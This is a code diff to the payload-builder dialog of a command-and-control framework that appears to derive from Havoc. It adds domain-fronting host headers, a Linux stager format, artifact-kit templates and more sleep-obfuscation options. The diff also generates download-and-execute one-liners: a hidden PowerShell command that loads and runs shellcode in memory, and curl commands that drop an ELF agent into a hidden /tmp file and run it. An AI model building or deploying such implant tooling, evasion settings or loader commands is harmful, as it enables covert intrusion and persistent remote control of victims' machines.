@@ -162,7 +162,10 @@ void Payload::setupUi( QDialog* Dialog )
     } );
 
     connect( ComboAgentType,  &QComboBox::currentTextChanged, this, [this]( const QString& ) { updateOneliner(); } );
-    connect( ComboListener,   &QComboBox::currentTextChanged, this, [this]( const QString& ) { updateOneliner(); } );
+    connect( ComboListener,   &QComboBox::currentTextChanged, this, [this]( const QString& ) {
+        prefillHostHeaderFromListener();
+        updateOneliner();
+    } );
     connect( ComboArch,       &QComboBox::currentTextChanged, this, [this]( const QString& ) { updateOneliner(); } );
 
     QMetaObject::connectSlotsByName( PayloadDialog );
@@ -381,6 +384,7 @@ auto Payload::CtxAgentPayloadChange( const QString& AgentType ) -> void
 
             ComboFormat->clear();
             ComboFormat->addItem( "Linux ELF" );
+            ComboFormat->addItem( "Linux Stager" );
 
             ComboArch->clear();
             ComboArch->addItem( "x64" );
@@ -508,6 +512,7 @@ auto Payload::DefaultConfig() -> void
     auto DemonConfig             = MugenX::Teamserver.DemonConfig;
     auto ConfigSleep             = new QTreeWidgetItem( TreeConfig );
     auto ConfigJitter            = new QTreeWidgetItem( TreeConfig );
+    auto ConfigHostHeader        = new QTreeWidgetItem( TreeConfig );
     auto ConfigServiceName       = ( QTreeWidgetItem* ) nullptr;
     auto ConfigServiceNameInput  = ( QLineEdit* ) nullptr;
 
@@ -527,6 +532,21 @@ auto Payload::DefaultConfig() -> void
     auto ConfigInjectionExecute  = new QTreeWidgetItem( ConfigInjection );
     auto ConfigInjectionSpawn64  = new QTreeWidgetItem( ConfigInjection );
     auto ConfigInjectionSpawn32  = new QTreeWidgetItem( ConfigInjection );
+    auto ConfigArtifactTemplate  = ( QTreeWidgetItem* ) nullptr;
+    auto ArtifactTemplateCombo   = ( QComboBox* ) nullptr;
+    auto ConfigCrystalPalace     = ( QTreeWidgetItem* ) nullptr;
+    auto CrystalPalaceCheck      = ( QCheckBox* ) nullptr;
+
+    if ( Format.compare( "Windows Shellcode" ) == 0 ) {
+        ConfigCrystalPalace = new QTreeWidgetItem( TreeConfig );
+        CrystalPalaceCheck  = new QCheckBox( "Use Crystal-Havoc workflow" );
+        ConfigArtifactTemplate = new QTreeWidgetItem( TreeConfig );
+        ArtifactTemplateCombo  = new QComboBox;
+        ArtifactTemplateCombo->addItems( QStringList() << "default" << "kayn" << "mugen-inject" );
+        ArtifactTemplateCombo->setEditable( true );
+        if ( ArtifactTemplateCombo->lineEdit() )
+            ArtifactTemplateCombo->lineEdit()->setPlaceholderText( "stub name → payloads/ArtifactKit/<name>.x64.bin" );
+    }
 
     auto Jitter = DemonConfig[ "Jitter" ].toInt();
     if ( Jitter < 0 || Jitter > 100 ) {
@@ -536,9 +556,10 @@ auto Payload::DefaultConfig() -> void
     auto SleepObfTechnique       = new QComboBox;
     auto SleepObfJmpBypass       = new QComboBox;
     auto SleepObfSpoofAddress    = new QLineEdit;
-    auto ConfigSleepLineEdit     = new QLineEdit( QString::number( DemonConfig[ "Sleep" ].toInt() ) );
-    auto ConfigJitterLineEdit    = new QLineEdit( QString::number( Jitter ) );
-    auto ConfigIndSyscallCheck   = new QCheckBox;
+    auto ConfigSleepLineEdit      = new QLineEdit( QString::number( DemonConfig[ "Sleep" ].toInt() ) );
+    auto ConfigJitterLineEdit     = new QLineEdit( QString::number( Jitter ) );
+    auto ConfigHostHeaderLineEdit = new QLineEdit( "" );
+    auto ConfigIndSyscallCheck    = new QCheckBox;
     auto ConfigInjectAlloc       = new QComboBox;
     auto ConfigInjectExecute     = new QComboBox;
     auto ConfigStackSpoof        = new QCheckBox;
@@ -552,8 +573,11 @@ auto Payload::DefaultConfig() -> void
     auto DefaultProxyLoading     = DemonConfig[ "ProxyLoading" ].toString();
     auto DefaultAmsiEtwPatching  = DemonConfig[ "AmsiEtwPatching" ].toString();
 
+    ConfigHostHeaderLineEdit->setPlaceholderText( "CDN hostname for domain fronting (blank = listener Host header)" );
+
     ConfigSleep->setFlags( Qt::NoItemFlags );
     ConfigJitter->setFlags( Qt::NoItemFlags );
+    ConfigHostHeader->setFlags( Qt::NoItemFlags );
     if ( Format.compare( "Windows Service Exe" ) == 0 )
     {
         ConfigServiceName->setFlags( Qt::NoItemFlags );
@@ -572,6 +596,7 @@ auto Payload::DefaultConfig() -> void
 
     ConfigSleepLineEdit->setObjectName( "ConfigItem" );
     ConfigJitterLineEdit->setObjectName( "ConfigItem" );
+    ConfigHostHeaderLineEdit->setObjectName( "ConfigItem" );
     ConfigIndSyscallCheck->setObjectName( "ConfigItem" );
     ConfigStackSpoof->setObjectName( "ConfigItem" );
     ConfigInjectAlloc->setObjectName( "ConfigItem" );
@@ -583,6 +608,10 @@ auto Payload::DefaultConfig() -> void
     SleepObfSpoofAddress->setObjectName( "ConfigItem" );
     ProxyLoading->setObjectName( "ConfigItem" );
     AmsiEtwPatch->setObjectName( "ConfigItem" );
+    if ( ArtifactTemplateCombo )
+        ArtifactTemplateCombo->setObjectName( "ConfigItem" );
+    if ( CrystalPalaceCheck )
+        CrystalPalaceCheck->setObjectName( "ConfigItem" );
 
     ConfigIndSyscallCheck->setChecked( DefaultIndSyscallCheck );
     ConfigStackSpoof->setChecked( DefaultStackDuplication );
@@ -590,7 +619,7 @@ auto Payload::DefaultConfig() -> void
     SleepObfJmpBypass->addItems( QStringList() << "None" << "jmp rax" << "jmp rbx" );
     ConfigInjectAlloc->addItems( QStringList() << "Win32" << "Native/Syscall" );
     ConfigInjectExecute->addItems( QStringList() << "Win32" << "Native/Syscall" );
-    SleepObfTechnique->addItems( QStringList() << "WaitForSingleObjectEx" << "Foliage" << "Ekko" << "Zilean" );
+    SleepObfTechnique->addItems( QStringList() << "WaitForSingleObjectEx" << "Foliage" << "Ekko" << "Cronos" << "Zilean" );
     ProxyLoading->addItems( QStringList() << "None (LdrLoadDll)" << "RtlRegisterWait" << "RtlCreateTimer" << "RtlQueueWorkItem" );
     AmsiEtwPatch->addItems( QStringList() << "None" << "Hardware breakpoints" );
 
@@ -604,8 +633,10 @@ auto Payload::DefaultConfig() -> void
         SleepObfTechnique->setCurrentIndex( 1 );
     else if ( DefaultSleepTechnique == "Ekko" )
         SleepObfTechnique->setCurrentIndex( 2 );
-    else if ( DefaultSleepTechnique == "Zilean" )
+    else if ( DefaultSleepTechnique == "Cronos" )
         SleepObfTechnique->setCurrentIndex( 3 );
+    else if ( DefaultSleepTechnique == "Zilean" )
+        SleepObfTechnique->setCurrentIndex( 4 );
 
     ProxyLoading->setCurrentIndex( 0 );
     if ( DefaultProxyLoading == "None" )
@@ -625,6 +656,7 @@ auto Payload::DefaultConfig() -> void
 
     TreeConfig->setItemWidget( ConfigSleep, 1, ConfigSleepLineEdit );
     TreeConfig->setItemWidget( ConfigJitter, 1, ConfigJitterLineEdit );
+    TreeConfig->setItemWidget( ConfigHostHeader, 1, ConfigHostHeaderLineEdit );
     if ( Format.compare( "Windows Service Exe" ) == 0 ) {
         TreeConfig->setItemWidget( ConfigServiceName,  1, ConfigServiceNameInput );
     }
@@ -639,9 +671,31 @@ auto Payload::DefaultConfig() -> void
     TreeConfig->setItemWidget( ConfigInjectionExecute, 1, ConfigInjectExecute );
     TreeConfig->setItemWidget( ConfigInjectionSpawn64, 1, ConfigSpawn64LineEdit );
     TreeConfig->setItemWidget( ConfigInjectionSpawn32, 1, ConfigSpawn32LineEdit );
+    if ( ConfigArtifactTemplate && ArtifactTemplateCombo ) {
+        ConfigArtifactTemplate->setFlags( Qt::NoItemFlags );
+        TreeConfig->setItemWidget( ConfigArtifactTemplate, 1, ArtifactTemplateCombo );
+        ConfigArtifactTemplate->setText( 0, "ArtifactTemplate" );
+    }
+    if ( ConfigCrystalPalace && CrystalPalaceCheck ) {
+        ConfigCrystalPalace->setFlags( Qt::NoItemFlags );
+        TreeConfig->setItemWidget( ConfigCrystalPalace, 1, CrystalPalaceCheck );
+        ConfigCrystalPalace->setText( 0, "CrystalPalace" );
+        QObject::connect( CrystalPalaceCheck, &QCheckBox::toggled, [ConfigIndSyscallCheck, ConfigStackSpoof]( bool on ) {
+            if ( on ) {
+                ConfigIndSyscallCheck->setChecked( false );
+                ConfigStackSpoof->setChecked( false );
+                ConfigIndSyscallCheck->setEnabled( false );
+                ConfigStackSpoof->setEnabled( false );
+            } else {
+                ConfigIndSyscallCheck->setEnabled( true );
+                ConfigStackSpoof->setEnabled( true );
+            }
+        } );
+    }
 
     ConfigSleep->setText( 0, "Sleep" );
     ConfigJitter->setText( 0, "Jitter" );
+    ConfigHostHeader->setText( 0, "HostHeader" );
 
     if ( Format.compare( "Windows Service Exe" ) == 0 ) {
         ConfigServiceName->setText( 0, "Service Name" );
@@ -663,6 +717,8 @@ auto Payload::DefaultConfig() -> void
     ConfigInjectionExecute->setText( 0, "Execute" );
     ConfigInjectionSpawn64->setText( 0, "Spawn64" );
     ConfigInjectionSpawn32->setText( 0, "Spawn32" );
+
+    prefillHostHeaderFromListener();
 }
 
 auto Payload::TenguDefaultConfig() -> void
@@ -674,6 +730,8 @@ auto Payload::TenguDefaultConfig() -> void
     auto ConfigSleep        = new QTreeWidgetItem( TreeConfig );
     auto ConfigJitter       = new QTreeWidgetItem( TreeConfig );
     auto ConfigUserAgent    = new QTreeWidgetItem( TreeConfig );
+    auto ConfigHostHeader   = new QTreeWidgetItem( TreeConfig );
+    auto ConfigStagerURI    = new QTreeWidgetItem( TreeConfig );
     auto ConfigKillDate     = new QTreeWidgetItem( TreeConfig );
     auto ConfigWorkingHours = new QTreeWidgetItem( TreeConfig );
     auto ConfigProxyHost    = new QTreeWidgetItem( TreeConfig );
@@ -685,6 +743,8 @@ auto Payload::TenguDefaultConfig() -> void
     auto ConfigSleepLineEdit        = new QLineEdit( QString::number( DemonConfig[ "Sleep" ].toInt() ) );
     auto ConfigJitterLineEdit       = new QLineEdit( QString::number( DemonConfig[ "Jitter" ].toInt() ) );
     auto ConfigUserAgentLineEdit    = new QLineEdit( "Mozilla/5.0" );
+    auto ConfigHostHeaderLineEdit   = new QLineEdit( "" );
+    auto ConfigStagerURILineEdit    = new QLineEdit( "/tengu.elf" );
     auto ConfigKillDateLineEdit     = new QLineEdit( "" );
     auto ConfigWorkingHoursLineEdit = new QLineEdit( "" );
     auto ConfigProxyHostLineEdit    = new QLineEdit( "" );
@@ -693,6 +753,8 @@ auto Payload::TenguDefaultConfig() -> void
     auto ConfigProxyUserLineEdit    = new QLineEdit( "" );
     auto ConfigProxyPassLineEdit    = new QLineEdit( "" );
 
+    ConfigHostHeaderLineEdit->setPlaceholderText( "CDN hostname for domain fronting (blank = listener Host header)" );
+    ConfigStagerURILineEdit->setPlaceholderText( "HTTP GET path where the full Tengu ELF is hosted" );
     ConfigKillDateLineEdit->setPlaceholderText( "YYYY-MM-DD (leave blank to disable)" );
     ConfigWorkingHoursLineEdit->setPlaceholderText( "e.g. 8:00-18:00 (leave blank to disable)" );
     ConfigProxyHostLineEdit->setPlaceholderText( "e.g. 192.168.1.1 (leave blank = env vars)" );
@@ -706,6 +768,8 @@ auto Payload::TenguDefaultConfig() -> void
     ConfigSleep->setFlags( Qt::NoItemFlags );
     ConfigJitter->setFlags( Qt::NoItemFlags );
     ConfigUserAgent->setFlags( Qt::NoItemFlags );
+    ConfigHostHeader->setFlags( Qt::NoItemFlags );
+    ConfigStagerURI->setFlags( Qt::NoItemFlags );
     ConfigKillDate->setFlags( Qt::NoItemFlags );
     ConfigWorkingHours->setFlags( Qt::NoItemFlags );
     ConfigProxyHost->setFlags( Qt::NoItemFlags );
@@ -717,6 +781,8 @@ auto Payload::TenguDefaultConfig() -> void
     ConfigSleepLineEdit->setObjectName( "ConfigItem" );
     ConfigJitterLineEdit->setObjectName( "ConfigItem" );
     ConfigUserAgentLineEdit->setObjectName( "ConfigItem" );
+    ConfigHostHeaderLineEdit->setObjectName( "ConfigItem" );
+    ConfigStagerURILineEdit->setObjectName( "ConfigItem" );
     ConfigKillDateLineEdit->setObjectName( "ConfigItem" );
     ConfigWorkingHoursLineEdit->setObjectName( "ConfigItem" );
     ConfigProxyHostLineEdit->setObjectName( "ConfigItem" );
@@ -728,6 +794,8 @@ auto Payload::TenguDefaultConfig() -> void
     ConfigSleep->setText( 0, "Sleep" );
     ConfigJitter->setText( 0, "Jitter" );
     ConfigUserAgent->setText( 0, "UserAgent" );
+    ConfigHostHeader->setText( 0, "HostHeader" );
+    ConfigStagerURI->setText( 0, "StagerURI" );
     ConfigKillDate->setText( 0, "KillDate" );
     ConfigWorkingHours->setText( 0, "WorkingHours" );
     ConfigProxyHost->setText( 0, "ProxyHost" );
@@ -739,6 +807,8 @@ auto Payload::TenguDefaultConfig() -> void
     TreeConfig->setItemWidget( ConfigSleep,        1, ConfigSleepLineEdit );
     TreeConfig->setItemWidget( ConfigJitter,       1, ConfigJitterLineEdit );
     TreeConfig->setItemWidget( ConfigUserAgent,    1, ConfigUserAgentLineEdit );
+    TreeConfig->setItemWidget( ConfigHostHeader,   1, ConfigHostHeaderLineEdit );
+    TreeConfig->setItemWidget( ConfigStagerURI,    1, ConfigStagerURILineEdit );
     TreeConfig->setItemWidget( ConfigKillDate,     1, ConfigKillDateLineEdit );
     TreeConfig->setItemWidget( ConfigWorkingHours, 1, ConfigWorkingHoursLineEdit );
     TreeConfig->setItemWidget( ConfigProxyHost,    1, ConfigProxyHostLineEdit );
@@ -746,6 +816,52 @@ auto Payload::TenguDefaultConfig() -> void
     TreeConfig->setItemWidget( ConfigProxyType,    1, ConfigProxyTypeCombo );
     TreeConfig->setItemWidget( ConfigProxyUser,    1, ConfigProxyUserLineEdit );
     TreeConfig->setItemWidget( ConfigProxyPass,    1, ConfigProxyPassLineEdit );
+
+    prefillHostHeaderFromListener();
+}
+
+auto Payload::prefillHostHeaderFromListener() -> void
+{
+    if ( ! TreeConfig )
+        return;
+
+    QLineEdit* hostHeaderEdit = nullptr;
+  for ( int i = 0; i < TreeConfig->topLevelItemCount(); ++i )
+    {
+        auto* item = TreeConfig->topLevelItem( i );
+        if ( item && item->text( 0 ) == QStringLiteral( "HostHeader" ) )
+        {
+            hostHeaderEdit = qobject_cast<QLineEdit*>( TreeConfig->itemWidget( item, 1 ) );
+            break;
+        }
+    }
+    if ( ! hostHeaderEdit )
+        return;
+
+    QString fromListener;
+    auto    listenerName = ComboListener->currentText().toStdString();
+    for ( auto& l : MugenX::Teamserver.Listeners )
+    {
+        if ( l.Name != listenerName )
+            continue;
+
+        if ( l.Protocol == MugenSpace::Listener::PayloadHTTP.toStdString()
+             || l.Protocol == MugenSpace::Listener::PayloadHTTPS.toStdString() )
+        {
+            try
+            {
+                auto http = std::any_cast<MugenSpace::Listener::HTTP>( l.Info );
+                fromListener = http.HostHeader;
+            }
+            catch ( ... )
+            {
+            }
+        }
+        break;
+    }
+
+    if ( ! fromListener.isEmpty() && hostHeaderEdit->text().trimmed().isEmpty() )
+        hostHeaderEdit->setText( fromListener );
 }
 
 auto Payload::GetConfigAsJson() -> QJsonDocument
@@ -888,8 +1004,11 @@ auto Payload::buildOneliner() -> QString
             return QString( "powershell -nop -w hidden -c \"$b=[System.Net.WebClient]::new().DownloadData('%1/demon.bin');$m=[System.Runtime.InteropServices.Marshal];$p=$m::AllocHGlobal($b.Length);$m::Copy($b,0,$p,$b.Length);$f=$m::GetDelegateForFunctionPointer($p,[Action]);$f.Invoke()\"" ).arg( base );
     }
 
-    if ( agent == "Tengu" )
+    if ( agent == "Tengu" ) {
+        if ( format == "Linux Stager" )
+            return QString( "curl -sL %1/tengu-stager.elf -o /tmp/.s && chmod +x /tmp/.s && /tmp/.s" ).arg( base );
         return QString( "curl -sL %1/tengu -o /tmp/.t && chmod +x /tmp/.t && /tmp/.t" ).arg( base );
+    }
 
     return {};
 }
